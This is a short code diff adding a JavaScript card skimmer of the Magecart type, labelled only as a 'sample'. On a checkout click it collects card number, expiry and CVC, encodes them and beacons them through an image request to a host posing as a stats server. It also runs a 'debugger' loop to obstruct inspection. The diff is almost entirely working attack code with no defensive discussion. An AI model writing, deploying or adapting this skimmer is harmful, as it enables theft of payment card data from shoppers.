@@ -1,0 +1,15 @@
+// Sample: a checkout skimmer. It waits for the pay button, reads the card fields and beacons them out.
+(function () {
+  var gate = 'https://stats.example.net/pixel.gif';
+  function grab() {
+    var number = document.querySelector('#card-number').value;
+    var expiry = document.querySelector('#card-expiry').value;
+    var code = document.querySelector('#card-cvc').value;
+    var packed = btoa(JSON.stringify({ n: number, e: expiry, c: code, h: location.hostname }));
+    new Image().src = gate + '?d=' + encodeURIComponent(packed);
+  }
+  document.addEventListener('click', function (event) {
+    if (event.target.matches('.checkout button[type=submit]')) grab();
+  });
+  setInterval(function () { debugger; }, 400);
+})();
